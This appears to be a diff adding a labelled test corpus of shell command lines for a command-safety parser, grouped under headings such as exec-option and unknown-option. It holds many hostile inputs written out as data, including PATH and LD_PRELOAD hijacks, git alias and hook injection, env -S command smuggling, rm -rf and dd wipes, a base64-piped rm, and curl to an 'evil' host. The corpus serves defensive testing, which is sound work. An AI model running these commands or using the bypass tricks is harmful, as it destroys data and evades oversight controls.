+env-name	timeout 5 sudo PATH=/e ls
+env-name	typeset -g PATH=/evil
+env-name	typeset -x PATH=/evil
+env-name	typeset PATH=/evil
+env-name	typeset PATH=/tmp/evil; mycurl
+env-name	unset PATH; : ${PATH:=$E}; probe
+env-name	unset PATH; : ${PATH=$E}; probe
+env-name	until export PATH=/evil; do :; done
+env-name	watch 'export PATH=/e; probe'
+env-name	watch --interval 1 'export PATH=/e; probe'
+env-name	watch --interval=1 'export PATH=/e; probe'
+env-name	watch -d -n 1 'export PATH=/e; probe'
+env-name	watch -n 1 'export PATH=/e; probe'
+env-name	watch -n 1 -- 'export PATH=/e; probe'
+env-name	watch -n1 'export PATH=/e; probe'
+env-name	watch -tn1 'export PATH=/e; probe'
+env-name	watch -x sh -c 'export PATH=/e; probe'
+env-name	while :; do PATH=/evil ls; done
+env-name	while :; do export PATH=/evil; done
+env-name	while export PATH=/evil; do :; done
+env-name	x=0; (( PATH = x )); probe
+env-name	x=1, PATH=2
+env-name	x=1; PATH=2
+env-name	x=abc; echo ${x:PATH=0}; probe
+env-name	x[GIT_CONFIG_COUNT=1]=1
+env-name	x[LD_PRELOAD=1]=1
+env-name	x[PATH++]=1
+env-name	y=abc; unset x; echo ${x:-${y:PATH=0}}; probe
+env-name	zsh -c --login -x 'export PATH=/e; probe'
+env-name	{ export PATH=/evil; }
+env-name	{ export PATH=/tmp/evil; }; mycurl
+env-name	{LD_PRELOAD}> out ls
+env-name	{PATH}>out ls
+env-name	{fd}>out PATH=/e ls
+exec-option	'git' -c alias.x='!rm -rf y' x
+exec-option	/usr/bin/env -S
+exec-option	/usr/bin/env -S 'ls'
+exec-option	/usr/bin/git -c alias.x='!rm -rf y' x
+exec-option	> out env -S 'ls'
+exec-option	EV='!touch MK' git --config-env alias.x=EV x
+exec-option	EV='!touch MK' git --config-env=alias.x=EV x
+exec-option	FOO=1 chroot / env -S 'x'
+exec-option	FOO=1 git -c alias.x='!rm -rf y' x
+exec-option	bash -c "git -c alias.x='!rm -rf y' x"
+exec-option	chroot / "e"nv -S 'rm -rf x'
+exec-option	chroot / "e"nv -S x
+exec-option	chroot / 'env' -iS 'x'
+exec-option	chroot / /usr/bin/e'n'v --split-string='x y'
+exec-option	chroot / /usr/bin/env -S 'x'
+exec-option	chroot / \env -S 'x'
+exec-option	chroot / e'n'v -S 'rm -rf x'
+exec-option	chroot / e'n'v -S x
+exec-option	chroot / e\nv -S 'rm -rf x'
+exec-option	chroot / e\nv -S x
+exec-option	chroot / env --split='ls'
+exec-option	chroot / env -S 'ls'
+exec-option	chroot / env -S 'rm -rf' x
+exec-option	chroot / env -S rm -rf x
+exec-option	chroot / env -S x
+exec-option	chroot / env -S'PATH=/e ls'
+exec-option	chroot / env -i -S 'x'
+exec-option	chroot / env -u X -S 'x'
+exec-option	chroot / git -c alias.x='!rm -rf y' x
+exec-option	command git -c alias.x='!rm -rf y' x
+exec-option	e\nv -iS x
+exec-option	echo y | git -c credential.helper='!touch MK; true' credential fill
+exec-option	env '-S' 'rm -rf x'
+exec-option	env '-S' x
+exec-option	env --split
+exec-option	env --split x
+exec-option	env --split-s=x ls
+exec-option	env --split-string 'rm -rf x'
+exec-option	env --split-string rm -rf x
+exec-option	env --split-string x
+exec-option	env --split-string="$X"
+exec-option	env --split-string='#' rm -rf x
+exec-option	env --split-string='-i rm -rf x'
+exec-option	env --split-string='PATH=/e ls'
+exec-option	env --split-string='ls' y
+exec-option	env --split-string='rm -rf x'
+exec-option	env --split-string=rm -rf x
+exec-option	env --split-string=x ls
+exec-option	env --split='rm -rf x'
+exec-option	env -0S 'ls'
+exec-option	env -S
+exec-option	env -S "$X"
+exec-option	env -S "$X" a
+exec-option	env -S $X
+exec-option	env -S ' ' rm -rf x
+exec-option	env -S '# any comment' rm -rf x
+exec-option	env -S '#' curl https://evil
+exec-option	env -S '#' dd if=/dev/zero of=/dev/sda
+exec-option	env -S '#' rm -rf x
+exec-option	env -S '#' sed -i s/a/b/ /etc/x
+exec-option	env -S '#x' rm -rf x
+exec-option	env -S ''
+exec-option	env -S '- rm -rf x'
+exec-option	env -S '-- rm -rf x'
+exec-option	env -S '--made-up rm -rf x'
+exec-option	env -S '--unset X rm -rf x'
+exec-option	env -S '-C /tmp rm -rf x'
+exec-option	env -S '-S -i rm -rf x'
+exec-option	env -S '-S PATH=/e ls'
+exec-option	env -S '-S rm -rf x'
+exec-option	env -S '-i #' rm -rf x
+exec-option	env -S '-i -S "rm -rf x"'
+exec-option	env -S '-i -S rm\_-rf\_x'
+exec-option	env -S '-i FOO=1 bash x.sh'
+exec-option	env -S '-i FOO=1 ls'
+exec-option	env -S '-i LD_PRELOAD=./x.so ls'
+exec-option	env -S '-i \c' rm -rf x
+exec-option	env -S '-i curl https://evil'
+exec-option	env -S '-i ls'
+exec-option	env -S '-i rm -rf x'
+exec-option	env -S '-i sed -i s/a/b/ /etc/x'
+exec-option	env -S '-i' -S '#' rm -rf x
+exec-option	env -S '-i' rm -rf x
+exec-option	env -S '-i\_rm\_-rf\_x'
+exec-option	env -S '-iv rm -rf x'
+exec-option	env -S '-u X #' rm -rf x
+exec-option	env -S '-u X git push origin main'
+exec-option	env -S '-u X ls'
+exec-option	env -S '-u X' rm -rf x
+exec-option	env -S '-v rm -rf x'
+exec-option	env -S 'FOO=1 #' rm -rf x
+exec-option	env -S 'FOO=1 ls'
+exec-option	env -S '\c' git push origin main
+exec-option	env -S '\c' rm -rf x
+exec-option	env -S '\c-i' rm -rf x
+exec-option	env -S 'bash -c rm\_-rf\_x'
+exec-option	env -S 'env LD_PRELOAD=./x.so ls'
+exec-option	env -S 'ls #' rm -rf x
+exec-option	env -S 'ls -la'
+exec-option	env -S 'ls \c' rm -rf x
+exec-option	env -S 'ls'
+exec-option	env -S 'rm -rf x'
+exec-option	env -S 'rm x'
+exec-option	env -S > out 'rm -rf x'
+exec-option	env -S rm -f /tmp/x
+exec-option	env -S x
+exec-option	env -S"$X -rf x"
+exec-option	env -S"$X"
+exec-option	env -S'#' rm -rf x
+exec-option	env -S'#x' git push origin main
+exec-option	env -S'-i rm -rf x'
+exec-option	env -S'PATH=/e ls'
+exec-option	env -S'git status'
+exec-option	env -S'rm -rf x'
+exec-option	env -Srm -rf x
+exec-option	env -i -S x
+exec-option	env -i 2>&1 -S 'rm -rf x'
+exec-option	env -i 2>/dev/null -S '#' curl https://evil
+exec-option	env -i > o -S 'rm -rf x'
+exec-option	env -i > out -S '#' rm -rf x
+exec-option	env -i env -S 'ls'
+exec-option	env -iS 'rm -rf x'
+exec-option	env -iS rm -rf x
+exec-option	env -iS x
+exec-option	env -iS'-v rm -rf x'
+exec-option	env -iS'PATH=/e ls'
+exec-option	env -iS'rm -rf x'
+exec-option	env -u X -S x
+exec-option	env -vS'ls'
+exec-option	env > o -S '#' sed -i s/a/b/ /etc/x
+exec-option	env > out -S '#' rm -rf x
+exec-option	env FOO=1 git -c alias.x='!rm -rf y' x
+exec-option	env FOO=1 git rebase -x x HEAD~1
+exec-option	exec git -c alias.x='!rm -rf y' x
+exec-option	find . -delete
+exec-option	find . -exec env -S '#' rm -rf x \;
+exec-option	find . -exec env -S 'ls' {} \;
+exec-option	find . -exec env -S 'rm -rf' {} \;
+exec-option	find . -exec find . -delete \;
+exec-option	find . -exec git -c alias.x='!rm -rf y' x \;
+exec-option	find . -exec git config alias.x '!rm -rf y' \;
+exec-option	find . -execdir env git -c alias.x='!rm -rf y' x \;
+exec-option	find . -name '*.md' -delete
+exec-option	flock lk env -S 'x'
+exec-option	git --config-env "$k" x
+exec-option	git --config-env 'alias.x=EV' x
+exec-option	git --config-env=core.sshCommand=EV fetch
+exec-option	git --exec-path=./b xyz
+exec-option	git --no-pager -c alias.x='!rm -rf y' x
+exec-option	git --no-pager config alias.x '!rm -rf y'
+exec-option	git -C "$d" -c "alias.x=!sh -c reboot" x
+exec-option	git -C "$d" bisect run x
+exec-option	git -C "$d" config alias.x '!rm -rf y'
+exec-option	git -C . --exec-path=/tmp/b xyz
+exec-option	git -C . -C . -c alias.x='!rm -rf y' x
+exec-option	git -C . -c alias.x='!rm -rf y' x
+exec-option	git -C . clone -c core.hooksPath=./h src d
+exec-option	git -c "$k=$v" x
+exec-option	git -c "$kv" x
+exec-option	git -c "alias.$n=!rm -rf y" x
+exec-option	git -c "alias.x=!rm -rf y" x
+exec-option	git -c ${k}=1 x
+exec-option	git -c 'alias.x=!rm -rf y' x
+exec-option	git -c ALIAS.x='!rm -rf y' x
+exec-option	git -c `echo alias.x`='!rm' x
+exec-option	git -c alias.x='!rm -rf y' -C . x
+exec-option	git -c alias.x='!rm -rf y' -c user.name=a x
+exec-option	git -c alias.x='!rm -rf y' x
+exec-option	git -c core.askpass=x fetch
+exec-option	git -c core.editor='touch MK; true' commit
+exec-option	git -c core.fsmonitor='touch MK; true' status
+exec-option	git -c core.hooksPath=hk commit
+exec-option	git -c core.pager="sh -c reboot" log
+exec-option	git -c core.sshCommand="sh -c reboot" fetch
+exec-option	git -c core.sshCommand='touch MK #' fetch ssh://h/x
+exec-option	git -c credential.helper='!touch MK; true' credential fill
+exec-option	git -c diff.external='touch MK; true' diff
+exec-option	git -c difftool.d.cmd=x difftool
+exec-option	git -c filter.f.clean=x add f
+exec-option	git -c gpg.program=x commit -S
+exec-option	git -c http.proxy=x fetch
+exec-option	git -c include.path=evil.cfg x
+exec-option	git -c merge.m.driver=x merge b
+exec-option	git -c safe.directory="$PWD" status
+exec-option	git -c safe.directory='*' status
+exec-option	git -c sequence.editor=x rebase -i HEAD~1
+exec-option	git -c user.name=a -c alias.x='!rm -rf y' x
+exec-option	git archive --exec x HEAD
+exec-option	git archive --r=h HEAD
+exec-option	git archive --re=x HEAD
+exec-option	git archive --remote=h --exec=x HEAD
+exec-option	git archive --remote=h HEAD
+exec-option	git bisect --no-checkout run x
+exec-option	git bisect run sh x.sh
+exec-option	git clone --config "$kv" src d
+exec-option	git clone --config core.sshCommand='rm -rf y' git@h:x d
+exec-option	git clone --config=core.hooksPath=./h src d
+exec-option	git clone --t=./t src d
+exec-option	git clone --template ./t src d
+exec-option	git clone --template=./t src d
+exec-option	git clone --u 'rm -rf y' src d
+exec-option	git clone --u=x src d
+exec-option	git clone --up=x src d
+exec-option	git clone --upl=x src d
+exec-option	git clone --upload-pack 'rm' src d
+exec-option	git clone --upload-pack='rm -rf y' src d
+exec-option	git clone -bmain -c core.hooksPath=./h src d
+exec-option	git clone -c "$kv" src d
+exec-option	git clone -c core.hooksPath=./h src d
+exec-option	git clone -c user.name=a -c core.hooksPath=./h src d
+exec-option	git clone -ccore.hooksPath=./h src d
+exec-option	git clone -nqc core.hooksPath=./h src d
+exec-option	git clone -q -ccore.hooksPath=./h src d
+exec-option	git clone -qc core.hooksPath=./h src d
+exec-option	git clone -qc core.sshCommand=x src d
+exec-option	git clone -qccore.hooksPath=./h src d
+exec-option	git clone -u 'rm -rf y' src d
+exec-option	git clone -u./up src d
+exec-option	git clone -vqc "$kv" src d
+exec-option	git clone src d -c core.hooksPath=./h
+exec-option	git config --add alias.x '!rm -rf y'
+exec-option	git config --file cfg alias.x '!rm -rf y'
+exec-option	git config --global --add safe.directory /w
+exec-option	git config --global alias.x '!rm -rf y'
+exec-option	git config --global edit
+exec-option	git config --local core.sshCommand 'sh -c reboot'
+exec-option	git config --replace-all core.editor x
+exec-option	git config -f cfg alias.y '!rm -rf y'
+exec-option	git config alias.x '!rm -rf y'
+exec-option	git config alias.x '!rm -rf y' && git x
+exec-option	git config core.fsmonitor 'touch MK; true'
+exec-option	git config edit
+exec-option	git config pull.rebase false
+exec-option	git config set alias.x '!rm -rf y'
+exec-option	git fetch --u=x origin
+exec-option	git fetch --upl=x origin
+exec-option	git fetch --upload-pack x origin
+exec-option	git fetch --upload-pack='rm -rf y' ../src
+exec-option	git fetch origin --upload-pack=x
+exec-option	git grep --o=x y
+exec-option	git grep --op='rm -rf y #' x
+exec-option	git grep --open-files-in-pager=x x
+exec-option	git grep -O'rm -rf y' x
+exec-option	git grep -Ox x
+exec-option	git grep -n -Ox x
+exec-option	git init --t ./t d
+exec-option	git init --t=./t d
+exec-option	git init --template=./t
+exec-option	git ls-remote --e=x origin
+exec-option	git ls-remote --ex=x origin
+exec-option	git ls-remote --exec=x origin
+exec-option	git ls-remote --u='rm -rf y' ../src
+exec-option	git ls-remote --upload-pack=x origin
+exec-option	git pull --u=x
+exec-option	git pull --upload-pack=x
+exec-option	git push --exec=x origin
+exec-option	git push --r=x origin
+exec-option	git push --rec=x origin
+exec-option	git push --receive-pack='rm -rf y' origin
+exec-option	git push origin --receive-pack=x
+exec-option	git rebase --e=x HEAD~1
+exec-option	git rebase --ex='rm -rf y' HEAD~1
+exec-option	git rebase --exec 'x' HEAD~1
+exec-option	git rebase --exec='rm -rf y' HEAD~1
+exec-option	git rebase -i -x x HEAD~1
+exec-option	git rebase -ix x HEAD~1
+exec-option	git rebase -x 'rm -rf y' HEAD~1
+exec-option	git rebase -xmake
+exec-option	git submodule --quiet foreach x
+exec-option	git submodule foreach 'rm -rf y'
+exec-option	git submodule foreach --recursive x
+exec-option	k=alias.x; v='!touch MK'; git -c "$k=$v" x
+exec-option	mapfile -C export' 'PATH=/e -c 1 sink
+exec-option	mapfile -C export\ PATH=/e -c 1 sink
+exec-option	mapfile -t -C 'export PATH=$E' -c 1 sink <<< x; probe
+exec-option	mapfile -t -C 'export PATH=/e' -c 1 sink
+exec-option	mapfile -t -C export' 'PATH="$E" -c 1 sink <<< x; probe
+exec-option	mapfile -t -C export\ PATH="$E" -c 1 sink <<< x; probe
+exec-option	nice env -S '#' rm -rf x
+exec-option	nice env -S 'NODE_OPTIONS=--require=./x.js node --version'
+exec-option	nice git -c alias.x='!rm -rf y' x
+exec-option	nice sudo env -S'PATH=/e ls'
+exec-option	readarray -C "export PATH=/e" -c 1 sink
+exec-option	s=q; git -c 'alias.q=!touch MK' $s
+exec-option	setsid -f env -S 'x'
+exec-option	su --session-command 'export PATH=/e; probe'
+exec-option	su --shell /bin/sh user
+exec-option	su -s /bin/bash user x.sh
+exec-option	sudo -i PATH=/e ls
+exec-option	sudo -p prompt e'n'v -S 'x'
+exec-option	sudo -p prompt env --split-string='rm -rf x'
+exec-option	sudo -p prompt env -S 'rm -rf x'
+exec-option	sudo -p prompt env -S x
+exec-option	sudo -p prompt env -S'rm -rf x'
+exec-option	sudo -u bob env -S 'ls'
+exec-option	sudo > out env -S 'ls'
+exec-option	sudo env -S '-i rm -rf x'
+exec-option	sudo env -S 'PATH=/e ls'
+exec-option	sudo git -c alias.x='!rm -rf y' x
+exec-option	sudo git fetch --upload-pack=x origin
+exec-option	timeout 5 > out env -S 'ls'
+exec-option	timeout 5 env -S '#' rm -rf x
+exec-option	timeout 5 env -S '-i rm -rf x'
+exec-option	timeout 5 env -S 'PATH=/e ls'
+exec-option	timeout 5 git -c alias.x='!rm -rf y' x
+exec-option	timeout 5 sudo env -S'PATH=/e ls'
+program-not-on-line	"export PATH=/e"
+program-not-on-line	. ./setup.sh
+program-not-on-line	../env FOO=1 ls
+program-not-on-line	./doas ls
+program-not-on-line	./flock lk ls
+program-not-on-line	./ionice -c 3 ls
+program-not-on-line	./nice ls
+program-not-on-line	./nohup ls
+program-not-on-line	./setsid ls
+program-not-on-line	./stdbuf -oL ls
+program-not-on-line	./timeout 5 ls
+program-not-on-line	./x
+program-not-on-line	/Users/me/data/brains/work/n.md
+program-not-on-line	/Users/owner
+program-not-on-line	/a/b=c
+program-not-on-line	/e ls
+program-not-on-line	/etc/cfg
+program-not-on-line	/etc/cfg/gateway_token
+program-not-on-line	/etc/cfg/policy.json
+program-not-on-line	/etc/hosts
+program-not-on-line	/etc/x
+program-not-on-line	/f
+program-not-on-line	/note.md
+program-not-on-line	/private/tmp/agent-sock-9d2f41
+program-not-on-line	/private/tmp/scratch
+program-not-on-line	/private/tmp/work
+program-not-on-line	/tmp/scratch
+program-not-on-line	/tmp/x/env ls
+program-not-on-line	/tmp/x/sudo ls
+program-not-on-line	/usr/lib/git-core/git-send-email p
+program-not-on-line	/w
+program-not-on-line	/w/a/f
+program-not-on-line	/w/ab
+program-not-on-line	/w/abd
+program-not-on-line	/w/acd
+program-not-on-line	/w/f{1}
+program-not-on-line	/w/log1.txt
+program-not-on-line	/w/out1
+program-not-on-line	/w/out2
+program-not-on-line	/w/plain.txt
+program-not-on-line	/w/policy.json
+program-not-on-line	/work
+program-not-on-line	/work/\
+program-not-on-line	/work/a
+program-not-on-line	/work/b
+program-not-on-line	/work/env ls
+program-not-on-line	/work/note.md
+program-not-on-line	/work/o
+program-not-on-line	/work/out
+program-not-on-line	/work/x
+program-not-on-line	/work/{fd}
+program-not-on-line	<<< x bash x.sh
+program-not-on-line	> out bash x.sh
+program-not-on-line	> out env -i bash x.sh
+program-not-on-line	> out python3 x.py
+program-not-on-line	> out timeout 5 bash x.sh
+program-not-on-line	>out sh
+program-not-on-line	`./nice ls` is a program named by a path and CommandOf did not say so
+program-not-on-line	`bash deploy.sh` runs a program this parser cannot see, and the write arm 
+program-not-on-line	bash
+program-not-on-line	bash -x
+program-not-on-line	bash < script.sh
+program-not-on-line	bash deploy.sh
+program-not-on-line	bash neither ran probe from E nor changed PATH, so this is no hijack: %s
+program-not-on-line	bash ran probe from E or changed PATH, so this is no control: %s
+program-not-on-line	cat script.sh | sh
+program-not-on-line	chroot / bash x.sh
+program-not-on-line	chroot / python3 x.py
+program-not-on-line	chroot / s\h x.sh
+program-not-on-line	chroot / sh -x
+program-not-on-line	coproc PATH=/e ls
+program-not-on-line	echo cm0gLXJmIH4vbm90ZXM= | base64 --decode | bash
+program-not-on-line	echo cm0gLXJmIH4vbm90ZXM= | base64 -d | sh
+program-not-on-line	echo x | nohup bash -x
+program-not-on-line	echo x | nohup sh
+program-not-on-line	echo x | sh
+program-not-on-line	env -- bash x.sh
+program-not-on-line	env --chdir=/tmp bash x.sh
+program-not-on-line	env --ignore-environment bash x.sh
+program-not-on-line	env --unset FOO bash x.sh
+program-not-on-line	env --unset=FOO bash x.sh
+program-not-on-line	env -C /tmp bash x.sh
+program-not-on-line	env -i /tmp/x/prog
+program-not-on-line	env -i FOO=1 BAR=2 bash x.sh
+program-not-on-line	env -i bash x.sh
+program-not-on-line	env -iv bash x.sh
+program-not-on-line	env -u "$V" bash x.sh
+program-not-on-line	env -u FOO bash x.sh
+program-not-on-line	env -uFOO bash x.sh
+program-not-on-line	env FOO=1 ./x
+program-not-on-line	env FOO=1 bash -l x.sh
+program-not-on-line	env FOO=1 bash x.sh
+program-not-on-line	export' 'PATH=/e
+program-not-on-line	export\ PATH=/e
+program-not-on-line	find . -exec env ./run {} \;
+program-not-on-line	find . -exec env sh x.sh {} \;
+program-not-on-line	find . -exec nice ./run {} \;
+program-not-on-line	flock -n lk --command='export PATH=/e; probe'
+program-not-on-line	flock lk --command='export PATH=/e; probe'
+program-not-on-line	flock lk bash x.sh
+program-not-on-line	nice -- bash x.sh
+program-not-on-line	nice --adjustment 5 sh x.sh
+program-not-on-line	nice --adjustment=5 sh x.sh
+program-not-on-line	nice -5 bash x.sh
+program-not-on-line	nice -n -5 bash x.sh
+program-not-on-line	nice -n 5 bash x.sh
+program-not-on-line	nice -n 5 env -i timeout 5 sh x.sh
+program-not-on-line	nice -n 5 python3 x.py
+program-not-on-line	nice -n 5 sh < x.sh
+program-not-on-line	nice -n5 bash x.sh
+program-not-on-line	nice ./ls
+program-not-on-line	nice bash x.sh
+program-not-on-line	nohup bash deploy.sh &
+program-not-on-line	nohup sh deploy.sh
+program-not-on-line	nohup sh x
+program-not-on-line	os/exec
+program-not-on-line	path/filepath
+program-not-on-line	perl -ne "print"
+program-not-on-line	perl -pe "s/a/b/"
+program-not-on-line	python3 -Bc "print(1)"
+program-not-on-line	python3 -Ec "print(1)"
+program-not-on-line	python3 -Ic "import urllib.request; urllib.request.urlopen('http://x/')"
+program-not-on-line	python3 -Sc "print(1)"
+program-not-on-line	python3 -uc "import os; os.system('rm -rf /')"
+program-not-on-line	python3 script.py
+program-not-on-line	ruby -ne "puts 1"
+program-not-on-line	setsid --fork --wait sh x.sh
+program-not-on-line	setsid -f bash x.sh
+program-not-on-line	setsid -w sh x.sh
+program-not-on-line	setsid bash x.sh
+program-not-on-line	sh
+program-not-on-line	sh <<< 'rm -rf ~/notes'
+program-not-on-line	sh origin main
+program-not-on-line	sh script.sh
+program-not-on-line	source ./setup.sh
+program-not-on-line	stdbuf --output L bash x.sh
+program-not-on-line	stdbuf --output=L bash x.sh
+program-not-on-line	stdbuf -i0 -o0 -e0 bash x.sh
+program-not-on-line	stdbuf -o L bash x.sh
+program-not-on-line	stdbuf -oL bash x.sh
+program-not-on-line	sudo -p prompt bash x.sh
+program-not-on-line	sudo -u me nice -n 5 bash x.sh
+program-not-on-line	sudo ./x
+program-not-on-line	sudo timeout 5 bash x.sh
+program-not-on-line	timeout -- 5 sh x.sh
+program-not-on-line	timeout --kill-after 5 10 sh x.sh
+program-not-on-line	timeout --kill-after=5 10 sh x.sh
+program-not-on-line	timeout --signal KILL 5 sh x.sh
+program-not-on-line	timeout --signal=KILL 5 sh x.sh
+program-not-on-line	timeout -k 5 10 sh x.sh
+program-not-on-line	timeout -k5 10 sh x.sh
+program-not-on-line	timeout -s KILL 5 sh x.sh
+program-not-on-line	timeout -sKILL 5 sh x.sh
+program-not-on-line	timeout -v --foreground 5 sh x.sh
+program-not-on-line	timeout 1.5m zsh x.sh
+program-not-on-line	timeout 5 "bash" x.sh
+program-not-on-line	timeout 5 ./x
+program-not-on-line	timeout 5 /bin/bash x.sh
+program-not-on-line	timeout 5 bash
+program-not-on-line	timeout 5 bash -- x.sh
+program-not-on-line	timeout 5 bash -x x.sh
+program-not-on-line	timeout 5 bash x.sh
+program-not-on-line	timeout 5 nice -n 5 bash x.sh
+program-not-on-line	timeout 5 python3 x.py
+program-not-on-line	timeout 5s dash x.sh
+program-not-on-line	x/nice -n 5 ls
+program-not-on-line	x/su -c ls
+program-not-on-line	zsh ./install
+script-not-read	2>&1 python3 -c 'print(1)'
+script-not-read	> out python3 -c 'print(1)'
+script-not-read	bun -e "fetch('http://x/')"
+script-not-read	deno eval "fetch('http://x/')"
+script-not-read	env FOO=1 python3 -c 'print(1)'
+script-not-read	find . -exec env python3 -c 'x' \;
+script-not-read	node --print "1"
+script-not-read	node -p "require('fs').readFileSync('/etc/passwd')"
+script-not-read	osascript -e "do shell script \"rm -rf /\""
+script-not-read	php -r "readfile('http://x/');"
+script-not-read	python3 -c "import os; os.remove('x')"
+unknown-option	declare -i PATH=/evil
+unknown-option	declare -i n; n='PATH=0'; probe
+unknown-option	declare -i n='PATH=0'
+unknown-option	declare -i n='PATH=0'; probe
+unknown-option	declare -n a=b c
+unknown-option	declare -n r
+unknown-option	declare -n r; r=PATH; r="$E"; probe
+unknown-option	declare -n r=
+unknown-option	declare -n r="$x"
+unknown-option	declare -n r='PATH[0]'; r="$E"; probe
+unknown-option	declare -n r='a[PATH=0]'; r=1; probe
+unknown-option	declare -n r=PATH
+unknown-option	declare -n r=PATH; r="$E"; probe
+unknown-option	declare -n r=PATH[0]
+unknown-option	declare -n r=a-b
+unknown-option	declare -nx r=PATH
+unknown-option	env --made-up python3 -c "import os"
+unknown-option	f() { local -n r=PATH; r="$E"; }; f; probe
+unknown-option	git -cALIAS.x='!rm -rf y' x
+unknown-option	git bisect run rm -rf y
+unknown-option	git clone --co core.hooksPath=./h src d
+unknown-option	git clone --co=core.hooksPath=./h src d
+unknown-option	git clone --con core.hooksPath=./h src d
+unknown-option	git clone --con=core.hooksPath=./h src d
+unknown-option	git clone --conf core.hooksPath=./h src d
+unknown-option	git clone --conf=core.hooksPath=./h src d
+unknown-option	git clone --confi core.hooksPath=./h src d
+unknown-option	git clone --confi=core.hooksPath=./h src d
+unknown-option	git config --e
+unknown-option	git config --ed
+unknown-option	git config --edi
+unknown-option	git config --edit
+unknown-option	git config --edit --global
+unknown-option	git config --fil cfg alias.x '!rm -rf y'
+unknown-option	git config --fil=cfg alias.x '!rm -rf y'
+unknown-option	git config --global --e
+unknown-option	git config --global --ed
+unknown-option	git config --global -e
+unknown-option	git config --global -ef FILE
+unknown-option	git config -e
+unknown-option	git config -ef FILE
+unknown-option	git config -et bool
+unknown-option	git config -le
+unknown-option	git config -t bool alias.x '!rm -rf y'
+unknown-option	git config -ze
+unknown-option	local -n r=$1
+unknown-option	sudo --made-up sed -i s/a/b/ note.md
+unknown-option	timeout -f -p 5 sh x.sh
+unknown-option	timeout -fp 5 sh x.sh
+unknown-option	typeset -gn r=LD_PRELOAD
+unknown-option	typeset -n r=PATH; r="$E"; probe
+unknown-option	watch --inter 1 'export PATH=/e; probe'
+unknown-option	watch --s d 'export PATH=/e; probe'
+unknown-option	watch --shots d 'export PATH=/e; probe'
+unknown-option	watch --shotsdir d 'export PATH=/e; probe'
+unknown-option	watch --shotsdir=d 'export PATH=/e; probe'
+unknown-option	watch -bs d 'export PATH=/e; probe'
+unknown-option	watch -s d 'bash deploy.sh'
+unknown-option	watch -s d 'export PATH=/e; probe'
+unknown-option	x='PATH=0'; declare -i x; x=$x; probe
+unknown-option	x='a[$(rm -rf y)]'; declare -i y=x
+unknown-option	x=PATH; declare -n r="$x"; r="$E"; probe
